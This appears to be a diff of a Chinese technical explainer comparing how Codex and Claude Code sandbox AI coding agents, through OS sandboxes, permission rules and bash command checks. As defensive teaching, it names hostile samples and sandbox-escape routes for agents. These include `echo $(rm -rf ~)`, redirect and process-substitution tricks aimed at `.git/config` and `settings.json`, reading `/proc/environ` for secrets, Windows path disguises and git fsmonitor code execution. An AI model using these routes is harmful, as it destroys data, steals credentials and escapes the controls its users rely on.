+    <figcaption>同一个可执行文件跑两趟：第一趟当「外层」用 bwrap 搭好文件系统视图，然后通过 arg0 把自己作为「内层」命令重新拉起，这次才在沙箱视图里装 seccomp，最后 execvp 真正要跑的命令。</figcaption>
+  </figure>
+
+  <pre><code>// linux-sandbox/src/linux_run_main.rs:176 — 两段式：bwrap 先（需 setuid），再重入装 seccomp
+if apply_seccomp_then_exec {
+    // 内层：bwrap 已建好文件系统视图后，才装 seccomp / no_new_privs
+    apply_permission_profile_to_current_thread(&amp;permission_profile, &amp;sandbox_policy_cwd,
+        /*apply_landlock_fs*/ false, allow_network_for_proxy, proxy_routing_active)?;
+    exec_or_panic(command);
+}</code></pre>
+
+  <p>
+    末尾那个 <code>?</code> 是 Rust 的<strong>错误传播运算符</strong>。要看懂它得先认识 <code>Result&lt;T, E&gt;</code>：<strong>这是一个「要么装着成功的结果 <code>T</code>、要么装着一个错误 <code>E</code>」的返回值</strong>——Rust 没有异常，函数把「成功还是失败」直接当成返回值交出来，调用方拿到它<em>必须先检查是哪一种</em>，不能直接当结果用。
+    （对着 C 风格的老写法看最清楚：那边是「返回一个错误码，真正的结果从出参指针带回来」，调用方得记着先查错误码。Rust 把这两样<em>合并成同一个返回值</em>，而且不检查就没法取到里面的值——编译器逼着你查。）
+    有了这个前提，<code>?</code> 就一句话：「成功就取出里面的值往下走，失败就当场把错误 <code>return</code> 出去」——它省掉的正是那一堆手写的 <code>if (err) return err;</code>。
+    <em>（顺带分清：Rust 里 <code>?</code> 跟在<strong>表达式后面</strong>是错误传播；前面 TS 里 <code>?</code> 跟在<strong>字段名后面</strong>是「可选字段」。同一个符号，两种语言，两码事。<code>|</code> 那个符号更是有四副面孔，见<a href="#glossary">页尾的表</a>。）</em>
+    入口在 <code>linux_run_main.rs:147</code> 的 <code>run_main</code>；「arg0 变身」的实现在 <code>arg0/src/lib.rs:93</code>——程序看自己被以什么名字（<code>argv[0]</code>）调起，据此决定这一趟是当外层还是当内层。（这个 <code>argv[0]</code> 把戏在 C 系程序里很常见，比如 busybox 就靠它让一个二进制变身成几十个命令。）
+    <span class="src">linux-sandbox/src/linux_run_main.rs:147,176 · arg0/src/lib.rs:93</span>
+  </p>
+
+  <p>
+    还有个细节体现 Codex 的偏执：对<strong>尚不存在</strong>的 <code>.git</code>/<code>.codex</code> 目录，bwrap 没法给它建只读的 bind mount（东西还没有，挂什么）。于是 Codex 起一个 <strong>inotify 线程</strong>（就是前面认过的那个文件系统事件监听机制）实时盯着父目录的 <code>IN_CREATE</code> 事件，agent 一旦创建 <code>.git</code>/<code>.codex</code>，就立刻删掉它并把退出码改成 1——堵死「趁它还不存在时先创建、再利用」这条<strong>首次创建绕过</strong>。
+    <span class="src">linux-sandbox/src/linux_run_main.rs:549（ProtectedCreateMonitor）</span>
+  </p>
+
+  <p>
+    最后一个小而实用的设计：Codex 会给沙箱里的进程设一个环境变量 <code>CODEX_SANDBOX</code>（<code>core/src/spawn.rs:20</code>）。它不是安全机制，是<strong>自检信号</strong>——跑在里面的代码（比如 Codex 自己的测试）能读一下这个变量，知道「我现在身处沙箱，网络是断的，别跑需要联网的用例」。
+  </p>
+
+  <h4>CC 侧：真身在外部包，本仓只有配置翻译与生命周期</h4>
+  <p>
+    CC 的 <code>package.json:30</code> 依赖 <code>"@anthropic-ai/sandbox-runtime": "*"</code>，<code>sandbox-adapter.ts:18-22</code> 从里面导入 <code>SandboxManager as BaseSandboxManager</code>、<code>SandboxRuntimeConfigSchema</code>、<code>SandboxViolationStore</code>。所有底层动作（<code>wrapWithSandbox</code>、<code>initialize</code>、<code>getFsReadConfig</code>、<code>getNetworkRestrictionConfig</code>、<code>waitForNetworkInitialization</code>）全部 forward 给这个外部包（见 <code>ISandboxManager</code> 导出对象 <code>:927-967</code>）。
+    <strong>本仓库里没有任何 seccomp/bwrap/seatbelt 的实际调用代码</strong>——想读 bwrap 的参数、seccomp 的 BPF 规则、SBPL profile，得去那个 npm 包。本仓库只干两件事：把配置翻译过去、管沙箱的生命周期。
+  </p>
+
+  <p>
+    沙箱到底开没开，由 <code>isSandboxingEnabled</code>（<code>sandbox-adapter.ts:532-547</code>）算，公式是四个条件全满足：<strong>平台支持 &amp;&amp; 依赖齐全 &amp;&amp; 在 <code>enabledPlatforms</code> 列表内 &amp;&amp; <code>settings.sandbox.enabled</code> 为 true</strong>。
+    「依赖齐全」由 <code>checkDependencies</code>（<code>:451</code>）检查，它做了 <strong>memoize</strong>——这是个编程习语，「把上次算出的结果按输入记下来，同样的输入直接返回、不再重复计算」，跟给一个纯函数手写一层结果缓存是一回事，这里就是避免每次都去磁盘重新探测那几个工具在不在。缺一样就返回 error，沙箱判为不可用（<code>:537</code>）。
+  </p>
+
+  <p>
+    这里有个很关键的用户体验修复（针对 issue #34044）：<code>getSandboxUnavailableReason</code>（<code>:562-592</code>）——当用户<em>明确开了</em>沙箱但它跑不起来时，给出人类可读的原因，<strong>避免「安全配置被静默忽略」</strong>。更硬的一档是 <code>failIfUnavailable</code>：设成 true 后，沙箱一旦不可用就<strong>启动即失败、退出码 1</strong>（宁可不启动，也不裸奔）。它默认 <code>false</code>，所以默认行为是打个警告「Commands will run WITHOUT sandboxing」然后继续。
+    <em>（认出来没有？这就是<a href="#gates">前面讲过的 fail closed / fail open</a> 在沙箱这一层的具体化：<code>failIfUnavailable=true</code> 是 fail closed（组件坏了就当拒绝、干脆不干活），默认的 <code>false</code> 是 fail open（组件坏了照样往下跑）。）</em>
+    <span class="src">sandbox-adapter.ts:451-547,562-592 · REPL.tsx:2351-2356 · cli/print.ts:598-609</span>
+  </p>
+
+  <h4>沙箱怎么启动、配置怎么翻译过去</h4>
+  <p>
+    CC 有两条启动路径：交互式 <strong>REPL</strong>（read-eval-print loop，就是那个「你说一句、它答一句」的交互式命令行界面；<code>REPL.tsx:2371</code> 调 <code>SandboxManager.initialize(sandboxAskCallback)</code>，失败就 <code>process.stderr.write</code> + <code>gracefulShutdownSync(1)</code>）和 <strong>headless / print 模式</strong>（headless ＝「没有交互界面、无人值守地跑」，比如在 CI 里、或被别的程序当子进程调用——<em>它的要害是：没法弹窗问用户，所有需要人点头的地方都得另想办法</em>；<code>cli/print.ts:620</code>）。<code>initialize</code> 内部长这样：
+  </p>
+
+  <pre><code>// src/utils/sandbox/sandbox-adapter.ts:759
+initializationPromise = (async () =&gt; {
+  if (worktreeMainRepoPath === undefined) {
+    worktreeMainRepoPath = await detectWorktreeMainRepoPath(getCwdState())
+  }
+  const settings = getSettings_DEPRECATED()
+  const runtimeConfig = convertToSandboxRuntimeConfig(settings)
+  await BaseSandboxManager.initialize(runtimeConfig, wrappedCallback)
+  settingsSubscriptionCleanup = settingsChangeDetector.subscribe(() =&gt; {
+    BaseSandboxManager.updateConfig(convertToSandboxRuntimeConfig(getSettings_DEPRECATED()))
+  })
+})()</code></pre>
+
+  <p>
+    读法：<code>async () =&gt; {...}</code> 是个异步 lambda，外面套一对 <code>(...)()</code> 表示<em>定义完立刻调用</em>；它返回一个 <code>Promise</code>（就是前面说的那张「以后会有结果」的欠条），<strong>同步地</strong>赋给 <code>initializationPromise</code>——这一步是<em>防竞态</em>的关键（<code>:757</code>）：谁后来也想初始化，看到这张欠条已经在了，就直接 <code>await</code> 它，而不会重复初始化一遍。<code>await</code> 就是「拿着欠条等结果」。
+    整段五件事：① 同步占坑防竞态；② 检测 git worktree 的主仓路径（整个 session 缓存）；③ <code>convertToSandboxRuntimeConfig</code> 把 CC 的 settings 翻译成外部包认的 runtime config；④ 调外部包的 <code>initialize</code>；⑤ 订阅 settings 变更，改了就动态 <code>updateConfig</code>。出错就清空这个 promise 允许重试（<code>:782-788</code>）。
+    另外 <code>wrappedCallback</code>（<code>:745-755</code>）在原回调外包了一层：若 <code>shouldAllowManagedSandboxDomainsOnly()</code> 为真，就直接拒绝一切网络请求。
+  </p>
+
+  <p>
+    翻译器 <code>convertToSandboxRuntimeConfig</code>（<code>sandbox-adapter.ts:172-381</code>）是精华，它决定沙箱里到底能碰什么。挑最有安全含量的几条：
+  </p>
+  <ul>
+    <li><strong>网络</strong>（<code>:177-220</code>）：从 <code>WebFetch(domain:xxx)</code> 这类<em>权限规则</em>里抽出允许/拒绝的域名，再加上 <code>sandbox.network.allowedDomains</code>；<code>allowManagedDomainsOnly</code> 开启时只认 policy 来源的域名。<em>看，这里策略规则被直接喂给了沙箱配置——两层在配置层就咬合了。</em></li>
+    <li><strong>可写目录 allowWrite</strong>（<code>:225</code>）：默认 <code>['.', getClaudeTempDir()]</code> + <code>--add-dir</code> 追加的目录 + <code>Edit(...)</code> allow 规则里的路径 + <code>sandbox.filesystem.allowWrite</code> + worktree 主仓。</li>
+    <li><strong>禁写目录 denyWrite</strong>（<code>:226,230-280</code>）：<strong>始终拒写所有 <code>settings.json</code></strong>（<code>:230-245</code>，防「改配置给自己放权」这种沙箱逃逸）+ 托管 drop-in 目录（drop-in ＝ 「往这个目录里丢一个文件就自动生效」的配置目录，Linux 上很常见）+ <code>.claude/skills</code>（原始和当前 cwd 两份）+ <strong>bare git repo 的文件</strong>（<code>HEAD</code>/<code>objects</code>/<code>refs</code>/<code>hooks</code>/<code>config</code>，<code>:257-280</code> 有一大段 SECURITY 注释）+ <code>Edit(...)</code> deny 规则。</li>
+    <li><strong>禁读 denyRead</strong>：<code>Read(...)</code> deny 规则 + <code>sandbox.filesystem.denyRead</code>。</li>
+    <li><strong>ripgrep</strong>（<code>:350-357</code>）：把自带的 <code>rg</code>（一个很快的代码搜索工具）注入进沙箱，否则沙箱里搜不了代码。</li>
+  </ul>
+  <p>
+    那个 bare git repo 的防护值得点一句它防的是什么。（<strong>bare repo</strong> ＝ 「裸仓库」：没有工作区、只有 <code>.git</code> 里那些内容的 git 仓库。）git 有个配置项 <code>core.fsmonitor</code>，能指定一个「文件系统监视程序」，git 操作时会<em>自动跑它</em>——只要能写进 <code>.git/config</code>（或伪造出一个能被 git 的 <code>is_git_directory()</code> 认出来的 bare repo），就等于又找到一条代码执行路径。所以 CC 把整个 bare repo 的文件都 denyWrite，动机和 Codex 保护 <code>.git</code> 完全一致。
+  </p>
+  <p>
+    还有一个 CC 特有的<strong>路径前缀约定</strong>（<code>resolvePathPatternForSandbox</code> @ <code>:99-119</code>）：<code>//path</code> → 真正的绝对路径 <code>/path</code>；单斜杠 <code>/path</code> → 相对 settings 文件所在目录；<code>~/path</code> 和 <code>./path</code> 原样透传。第一次见会懵，记住「双斜杠才是绝对路径」就行。
+    <span class="src">sandbox-adapter.ts:99-119,172-381,730-792</span>
+  </p>
+
+  <h4>一条 bash 命令怎么被塞进沙箱</h4>
+  <p>
+    「这条命令要不要进沙箱」由 <code>shouldUseSandbox</code> 决定，逻辑短而清楚：
+  </p>
+
+  <pre><code>// src/tools/BashTool/shouldUseSandbox.ts:130
+export function shouldUseSandbox(input): boolean {
+  if (!SandboxManager.isSandboxingEnabled()) return false
+  if (input.dangerouslyDisableSandbox &amp;&amp; SandboxManager.areUnsandboxedCommandsAllowed())
+    return false                        // allowUnsandboxedCommands=false 时，这个参数被完全忽略
+  if (!input.command) return false
+  if (containsExcludedCommand(input.command)) return false  // 注释明确：excludedCommands 不是安全边界
+  return true
+}</code></pre>
+
+  <p>
+    四个 <code>return false</code> 就是四条「不进沙箱」的路：沙箱没开、模型显式要求裸跑（且配置允许）、没命令、命中排除名单。
+    <code>containsExcludedCommand</code>（<code>:21-128</code>）会把复合命令拆成子命令，逐个和 <code>sandbox.excludedCommands</code> 匹配（prefix/exact/wildcard），还会<em>迭代</em>剥掉 <code>FOO=bar</code> 这种环境变量前缀和 <code>timeout 30</code> 这种 wrapper，直到剥不动为止（防止用一层壳把命令藏起来）。
+    <strong>但代码注释（<code>:18-20</code>）明确声明 <code>excludedCommands</code> 不是安全边界</strong>——它只是个便利功能，能绕过它不算 bug，因为真正的控制是会弹窗的权限系统。这种「主动声明自己不是安全边界」的注释很难得，省了后来者一堆误判。
+  </p>
+
+  <p>
+    决定进沙箱后，执行处（<code>Shell.ts:259-273</code>）用 <code>wrapWithSandbox</code> 把命令<em>包一层</em>——在 Linux 上返回的就是 <code>bwrap ... -- &lt;shell&gt; -c '&lt;cmd&gt;'</code> 这样一整个包裹后的命令字符串，然后照常 <code>spawn</code> 执行（<code>Shell.ts:316</code>）：
+  </p>
+
+  <pre><code>// src/utils/Shell.ts:259
+if (shouldUseSandbox) {
+  commandString = await SandboxManager.wrapWithSandbox(
+    commandString, sandboxBinShell, undefined, abortSignal,
+  )
+  await fs.mkdir(sandboxTmpDir, { mode: 0o700 })   // 沙箱临时目录，0700（仅本人可读写）
+}</code></pre>
+
+  <p>
+    <code>wrapWithSandbox</code>（<code>sandbox-adapter.ts:704-725</code>）会先 <code>await</code> 那个 <code>initializationPromise</code>，确保沙箱已就绪，再 forward 给外部包。
+    命令跑完后 <code>cleanupAfterCommand()</code>（<code>Shell.ts:392</code>）做清理，其中 <code>scrubBareGitRepoFiles()</code>（<code>sandbox-adapter.ts:404-414</code>）负责删掉 bwrap 在宿主机上留下的 0 字节「幽灵 dotfile」——这是防 bare-repo 逃逸的后半段（前半段是那条 denyWrite）。
+    沙箱化 PowerShell 还有特殊处理（<code>Shell.ts:247-257</code>）：预先包装成 <code>pwsh -NoProfile -NonInteractive -EncodedCommand &lt;base64&gt;</code>，内层 shell 用 <code>/bin/sh</code>。
+    <span class="src">shouldUseSandbox.ts:18-153 · Shell.ts:203-273,316,385-393 · sandbox-adapter.ts:404-414,704-725</span>
+  </p>
+
+  <div class="key">
+    <span class="l">小结 · 沙箱层</span>
+    ① <strong>沙箱不是这两个项目发明的东西，是操作系统的现成能力</strong>：Linux 上 bwrap（造文件系统视图）+ seccomp（禁危险 syscall），macOS 上 sandbox-exec。两个项目在这件事上技术选型一模一样。<br>
+    ② <strong>区别只在代码归谁</strong>：CC 把真身外包给一个 npm 包（本仓只剩配置翻译 + 生命周期管理），Codex 自己一行行写在仓库里。<br>
+    ③ <strong>最值得抄的一手是 Codex 的两段式 arg0 重入</strong>——因为 <code>no_new_privs</code> 会禁掉 bwrap 依赖的 setuid，所以必须先 bwrap 后 seccomp，同一个二进制跑两趟解决。这类「顺序不能反」的坑，不踩一遍想不到。
+  </div>
+
+  <h2>网络限制：域名白名单 + 运行时问一句</h2>
+  <p>
+    沙箱里的网络不是「全开或全关」这么粗。CC 从 <code>WebFetch(domain:xxx)</code> 权限规则和 <code>sandbox.network.allowedDomains</code> 抽出域名白名单；<strong>运行时碰到白名单外的未知域名，会反过来弹一句问你</strong>——这就是 <code>SandboxAskCallback</code> 机制。
+    交互模式下弹 <code>SandboxPermissionRequest</code> UI（<code>REPL.tsx:2248</code> 挂的回调），三个选项：Yes / Yes-别再问了 / No，选了「别再问了」就持久化进 settings；
+    headless 模式（前面说过：无人值守，弹不了窗）下由 <code>createSandboxAskCallback</code>（<code>structuredIO.ts:731-753</code>）通过 <code>can_use_tool</code> 这个 control_request 协议去问「SDK 宿主」——也就是<em>那个把 CC 当库调起来的上层程序</em>，让它替用户拿主意（工具名用 <code>SANDBOX_NETWORK_ACCESS_TOOL_NAME</code>）；问不到就默认拒绝。
+    <em>注意这里两层又咬合了：沙箱在运行时把「未知域名」这件事，反过来交给策略层（问用户）去裁决。</em>
+  </p>
+  <p>
+    Unix socket（本机进程间通信用的套接字，走文件路径而不是 IP 端口）有个平台差异，很能说明「沙箱能力受制于内核」：<strong>macOS 能按路径白名单</strong>（<code>allowUnixSockets</code>：只许连这几条路径的 socket），<strong>Linux 却只能全开或全关</strong>（<code>allowAllUnixSockets</code>）。
+    这不是偷懒，是 seccomp 的能力天花板——原因值得展开一下，因为它解释了「为什么 seccomp 有些事天生做不到」：
+  </p>
+  <ul>
+    <li><strong>先分清程序的两块地盘。</strong>一个进程自己的那块内存（存着它的变量、字符串），归它自己管，行话叫<em>用户态</em>；内核有自己的一块地盘，行话叫<em>内核态</em>。两块地盘是隔开的，进程要办事（读文件、连网络）就得发一次 syscall，喊内核帮忙——这就是本页开头讲过的「穿过内核那道门」。</li>
+    <li><strong>seccomp 那张过滤表（那段 BPF），是跑在<em>内核</em>这边的。</strong>而它能看到的东西，只有 syscall 递进来的那几个「号码牌」：<em>第几号 syscall，以及几个参数寄存器里分别是什么数值</em>。<strong>寄存器只装得下数值，装不下一个字符串。</strong></li>
+    <li><strong>而路径恰恰是个字符串。</strong>进程连一个 Unix socket 时，寄存器里放的<em>不是路径本身</em>，只是「这个路径字符串搁在我进程内存里的哪个地址」——一个<strong>指针</strong>。字符串本体还躺在用户态那边。</li>
+    <li><strong>所以过滤器想按路径判断，就得顺着这个指针，跑到进程的内存里去把字符串捞出来读——而 seccomp 明确不干这件事。</strong>不光是麻烦，更是<em>不安全</em>：过滤器读完那块内存、判定「这条路径没问题」之后、内核真正拿它去连接<em>之前</em>，那个进程完全可以偷偷把内存里的内容换成别的路径。<strong>检查时是 A，使用时变成了 B</strong>（这类漏洞有个专名叫 TOCTOU，time-of-check to time-of-use），检查就成了摆设。</li>
+  </ul>
+  <p>
+    <strong>一句话：seccomp 只认寄存器里的数值，不跟指针。</strong>于是「按路径过滤 Unix socket」这件事在 Linux 上根本无从判起，只剩「全开或全关」这一个选择。
+    <em>这正好从反面印证了<a href="#conclusion">开头那个「这一页的结论」框</a>里的那条道理——原话不必回去翻，就是这一句：<strong>一条策略，往往只有某一层兜得住。</strong>正面的例子是 <code>deny-read</code>（不许读某个文件）：只有内核沙箱兜得住它，门禁那层无能为力（<a href="#coupling">「耦合处」那一节</a>会细讲）。而这里是反面的例子：「按路径过滤 Unix socket」在 Linux 上连内核沙箱都兜不住——想拦，就只能换一层去拦。</em>
+  </p>
+  <p>
+    本地代理走 <code>httpProxyPort</code> / <code>socksProxyPort</code>，配合 <code>waitForNetworkInitialization</code>（<code>execHttpHook.ts:33</code> 里等代理就绪）。
+    Codex 那边对应的是 <code>NetworkSandboxPolicy</code>（Restricted / Enabled）+ execpolicy 的 <code>NetworkRule{host, protocol, decision}</code>；受限网络走 managed proxy 模式（bwrap <code>--unshare-net</code> + 命名空间内 TCP 桥，就是前面说的 socat 那条「唯一的出网小门」），代理相关的环境变量它认 <code>PROXY_URL_ENV_KEYS</code> 里 <strong>14 个以上</strong>。
+    <span class="src">cc: REPL.tsx:2248-2300 · structuredIO.ts:731-753 · SandboxPermissionRequest.tsx:8-66 · sandboxTypes.ts:25-39 · cx: network-proxy/src/proxy.rs:396</span>
+  </p>
+
+  <h2>文件系统限制：两层，缺一不可</h2>
+  <p>
+    文件系统正好是「两层缺一不可」的活标本，两个项目都做了双保险：<strong>（1）应用层权限</strong>（file 工具的 <code>checkPermissions</code>，跑之前判）+ <strong>（2）OS 层沙箱</strong>（bwrap/seatbelt 的 allowWrite/denyWrite mount，跑起来内核强制）。
+  </p>
+  <p>
+    CC 的应用层 <code>checkWritePermissionForTool</code>（<code>filesystem.ts:1205-1412</code>）和前面那条「十步管线」是同一个套路：<strong>严格按顺序过闸，先命中先返回</strong>：
+  </p>
+  <ol>
+    <li><strong>deny 规则</strong>（<code>:1219-1237</code>）：命中就拒。这里比对的是 <em>symlink（软链接）解析后的真实路径</em>——防「用一个软链接指向敏感文件、借此骗过检查」。</li>
+    <li><strong>内部可编辑路径放行</strong>（<code>:1245</code>）：plan 文件、scratchpad（agent 自己的草稿区）这类 harness 内部路径，直接允许写。</li>
+    <li><strong><code>.claude/**</code> 的 session 级 allow</strong>（<code>:1252-1300</code>）：针对 <code>.claude</code> 目录，用户可以给一个<em>只在本次会话有效</em>的临时放行，用它绕过下面第 4 步的安全块——<em>仅限本次会话</em>，退出即失效，防止「授权一次、永久放权」。</li>
+    <li><strong>safetyCheck（敏感路径闸）</strong>（<code>checkPathSafetyForAutoEdit</code> @ <code>:620-665</code>）：分两档，紧接着单独展开。</li>
+    <li><strong>ask 规则</strong>：命中就弹窗问你。</li>
+    <li><strong>acceptEdits 且在工作目录内</strong>（<code>:1366</code>）：当前处于「自动接受编辑」模式、且路径落在工作目录里 → 允许。</li>
+    <li><strong>allow 规则</strong>：命中就允许。</li>
+    <li><strong>默认 ask</strong>：一路没人表态，兜底弹窗问你（路径越出工作目录时，原因记为 <code>workingDir</code>）。</li>
+  </ol>
+  <p>
+    第 4 步的 <strong>safetyCheck</strong> 自己又分两档，分界线是那个 <code>classifierApprovable</code> 布尔——「AI 分类器能不能替你点头」（AI 分类器 ＝ 用一个模型代替人来判「该不该放行」，本页后面「用模型当审批员」那节展开）：
+  </p>
+  <ul>
+    <li><strong>可疑的 Windows 路径写法 → 连 AI 分类器都不许放行</strong>（<code>:560-599</code>，只能拒或要人工确认）。这几种是 Windows 上经典的「换个写法把同一个文件伪装一下、绕过按文件名做的检查」手法，比较冷门，逐个点一下：
+      <ul>
+        <li><strong>NTFS 数据流</strong>（写法像 <code>文件名:隐藏流名</code>）：NTFS 允许给一个文件挂上「附加数据流」，真正的内容藏在冒号后面那个名字里，普通目录列表根本看不见——可以拿它偷藏数据，或绕过只按主文件名匹配的黑名单。</li>
+        <li><strong>8.3 短文件名</strong>（<code>PROGRA~1</code> 就是 <code>Program Files</code> 的别名）：Windows 为兼容老 DOS，给长文件名自动保留一个「8 字符主名 + 3 字符扩展名」的<em>等价短别名</em>。同一个文件两个名字，黑名单只认长名，短名就能溜进去。</li>
+        <li><strong>长路径前缀 / 尾随点与空格 / <code>...</code></strong>：Windows 会自动吃掉文件名结尾的点和空格，于是 <code>settings.json.</code> 和 <code>settings.json</code> 落到磁盘上是同一个文件，但字符串匹配时不一样。</li>
+        <li><strong>DOS 设备名</strong>（<code>CON</code> / <code>PRN</code> / <code>AUX</code> / <code>NUL</code>）：Windows 保留的设备名，当普通文件名用会触发特殊行为，历史上一直是一类攻击面。</li>
+        <li><strong>UNC 路径</strong>（<code>\\server\share</code> 这种双反斜杠开头的写法）：指向网络共享或本机的特殊命名空间，能绕开只认本地绝对路径的检查。</li>
+      </ul>
+      正因为这些写法本身就带着「想绕过」的意图，CC 干脆规定：碰到它们，连 AI 分类器都无权放行。</li>
+    <li><strong>敏感文件 / 目录 → 分类器<em>可以</em>批准</strong>（风险没那么绝对）。这里是两张写死的清单：<code>DANGEROUS_FILES</code>（<code>:57-68</code>：<code>.bashrc</code>/<code>.gitconfig</code>/<code>.zshrc</code>/<code>.mcp.json</code>/<code>.claude.json</code> 等——这些文件里都能塞「下次启动/下次操作时自动执行」的东西）和 <code>DANGEROUS_DIRECTORIES</code>（<code>:74-79</code>：<code>.git</code>/<code>.vscode</code>/<code>.idea</code>/<code>.claude</code>）。</li>
+  </ul>
+  <p>
+    最后两个横贯全流程的细节：所有路径比较都先过 <code>normalizeCaseForComparison</code>（<code>:90-92</code>）恒转小写，堵掉 <code>.cLauDe/Settings.locaL.json</code> 这种「大小写换着写来骗过匹配」的绕过；<code>pathInAllowedWorkingPath</code>（<code>:683-707</code>）检查路径（同样含 symlink 解析）是否落在 <code>additionalWorkingDirectories</code> + 原始 cwd 之内。
+    <span class="src">filesystem.ts:57-79,90-92,560-665,683-707,1205-1412</span>
+  </p>
+  <p>
+    Codex 的对应物就是前面那个 <code>resolve_access_with_cwd</code>（前缀匹配 + 最具体者赢 + 默认 Deny）+ 三个受保护 metadata 目录 + inotify 防首次创建。两边思路一致：<strong>应用层拦「该不该写」，内核层保证「就算它硬写也写不进去」。</strong>
+  </p>
+
+  <h2>Shell 限制：一边堆满检查，一边故意什么都不查</h2>
+  <p>
+    Bash 是最危险的工具，两边对它的处理也最能看出哲学差异——而且是<strong>正好相反</strong>的两种哲学。
+  </p>
+
+  <h3><span class="tag tag-cc">ClaudeCode</span>：语法树 + 23 项正则，堆到牙齿</h3>
+  <p>
+    CC 的 <code>bashToolHasPermission</code>（<code>bashPermissions.ts:1663-2200+</code>）是全仓最复杂的单个函数。核心思路是<strong>把命令解析成语法树（AST）再逐段审</strong>，而不是拿正则瞎猜。
+    （<strong>AST</strong> ＝ abstract syntax tree，抽象语法树：编译器前端把源码解析成的那棵树，clang 干的就是这事。这里是把一条 shell 命令当「源码」解析成树，好知道「哪个词是命令、哪个是参数、哪里嵌套了另一条命令」。<strong>tree-sitter</strong> 则是一个通用的解析器库，能把各种语言的源码解析成 AST，这里用它解析 bash。）
+  </p>
+  <ul>
+    <li><strong>step 0：AST 解析</strong>（<code>:1670-1806</code>）：优先用 tree-sitter（开关是 <code>feature('TREE_SITTER_BASH')</code>，又一个<a href="#gates">远程开关</a>）把命令解析成 <code>SimpleCommand[]</code>，或判为 <code>'too-complex'</code>。太复杂（含命令替换、展开、控制流）→ 先尊重 deny 规则、然后 <code>ask</code>（<code>:1741-1769</code>）；能解析但 <code>checkSemantics</code> 不过（zsh builtin、<code>eval</code> 之类）→ <code>ask</code>。整个检查可用环境变量 <code>CLAUDE_CODE_DISABLE_COMMAND_INJECTION_CHECK</code> 关掉。</li>
+    <li><strong>legacy 正则回退</strong>（<code>:1808-1827,2078-2142</code>）：tree-sitter 不可用时退回 <code>bashCommandIsSafe_DEPRECATED</code>（<code>bashSecurity.ts:2257</code>），跑约 <strong>23 项</strong>正则检查（<code>BASH_SECURITY_CHECK_IDS</code> @ <code>bashSecurity.ts:77-101</code>），外加一张 zsh 危险命令集 <code>ZSH_DANGEROUS_COMMANDS</code>（<code>:45-74</code>：<code>zmodload</code>/<code>emulate</code>/<code>sysopen</code>/<code>ztcp</code>/<code>zsocket</code> 这些模块攻击面）。</li>
+    <li><strong>子命令与操作符</strong>：<code>splitCommand</code> 拆分，<code>checkCommandOperatorPermissions</code> 处理 <code>|</code>（管道）/ <code>&gt;</code>（重定向到文件）/ <code>&amp;</code>（后台运行），逐段验证 + 约束重定向的目标路径（<code>checkPathConstraints</code> @ <code>pathValidation.ts:1013-1038</code>，防 <code>cd .claude &amp;&amp; mv x settings.json</code> 这种 cd+重定向绕过）。子命令数上限 <code>MAX_SUBCOMMANDS_FOR_SECURITY_CHECK = 50</code>（<code>bashPermissions.ts:103</code>），超了直接 <code>ask</code>。</li>
+  </ul>
+  <span class="src">bashPermissions.ts:103,1270-1359,1663-2200 · bashSecurity.ts:12-101,45-74,2257 · pathValidation.ts:1013-1038</span>
+
+  <div class="note">
+    <strong>那 23 项正则到底在防什么？挨个用大白话点一下。</strong>这些手法都很偏，不用背，抓住一句就够：<em>shell 里有太多「换种写法就能偷偷多跑一条命令、或多读一个文件」的花招，那 23 项就是逐一堵这些花招。</em>
+    <ul>
+      <li><strong>命令替换 <code>$(...)</code> / 反引号 <code>`...`</code></strong>：shell 会先把括号里那段<em>当成命令跑掉</em>、再把它的输出拼回原命令。所以 <code>echo $(rm -rf ~)</code> 表面在 <code>echo</code>，其实先跑了 <code>rm -rf ~</code>——把一条命令藏进另一条里的经典手法。</li>
+      <li><strong>进程替换 <code>&lt;(...)</code> / <code>&gt;(...)</code></strong>：把「一条命令的输出/输入」伪装成一个临时文件塞给别的命令，同样能夹带执行，只是伪装得更像在读写文件。CC 注释里点名的一个真实逃逸就是 <code>&gt;(tee .git/config)</code>。</li>
+      <li><strong>zsh 的 <code>=cmd</code> 展开</strong>：在 zsh 里 <code>=git</code> 会被自动替换成 <code>git</code> 的<em>完整绝对路径</em>。攻击者可以借这种「写法 A 其实等于路径 B」的展开，绕过只按命令原文匹配的黑名单。</li>
+      <li><strong>IFS 注入</strong>：<code>IFS</code> 是 shell 用来「按哪些字符切词」的分隔符变量（默认空格/制表/换行）。改掉它，就能让一串本来连在一起的字符被重新切成「命令 + 参数」，拼出一条黑名单没预料到的命令。</li>
+      <li><strong><code>/proc/environ</code> 访问</strong>：Linux 下每个进程的环境变量都能从 <code>/proc/&lt;pid&gt;/environ</code> 这个伪文件读出来——里面常有密钥、token。命令里出现读它的动作，多半是想偷凭据。</li>
+      <li><strong>brace 展开 <code>{a,b}</code></strong>：<code>cp file{,.bak}</code> 会展开成 <code>cp file file.bak</code>。它能把一段看着人畜无害的字符串<em>膨胀</em>成好几个目标，绕过按最终字面量匹配的检查。</li>
+      <li><strong>Unicode 空白 / 控制字符</strong>：用一个长得像空格、其实是别的码点的字符，或塞进不可见控制字符，让命令<em>在人眼里和在解析器眼里长得不一样</em>。</li>
+    </ul>
+    看懂每种花招不是重点，重点是体会 CC 为什么要摆这么一大张正则表 + 语法树双保险——shell 的「歧义写法」实在太多，任何单一手段都堵不全。
+  </div>
+
+  <h3><span class="tag tag-cx">Codex</span>：黑名单薄得只有两条，全押在沙箱上</h3>
+  <p>
+    Codex 的路子是：命令先过 execpolicy 规则；没命中就走<strong>启发式</strong>（heuristic ＝ 靠一组经验规则来猜，不追求绝对正确，只求大部分时候管用；<code>exec_policy.rs:634</code>）——先查安全白名单（<code>is_safe_command.rs:67</code>：<code>cat</code>/<code>ls</code>/<code>grep</code>/<code>git</code> 等只读命令，对 <code>find</code>/<code>rg</code>/<code>base64</code> 这几个还额外校验参数，因为它们能被参数改造成「写文件」或「读任意文件」），再查危险命令表。而它的危险表<strong>薄得惊人</strong>：
+  </p>
+
+  <pre><code>// shell-command/src/command_safety/is_dangerous_command.rs:145 — 危险命令表（故意很轻）
+fn is_dangerous_to_call_with_exec(command: &amp;[String]) -&gt; bool {
+    match command.first().map(String::as_str) {
+        Some("rm") =&gt; matches!(command.get(1).map(String::as_str), Some("-f" | "-rf")),
+        Some("sudo") =&gt; is_dangerous_to_call_with_exec(&amp;command[1..]),
+        _ =&gt; false,   // 其余一律不认，全靠沙箱兜底
+    }
+}</code></pre>
+
+  <p>
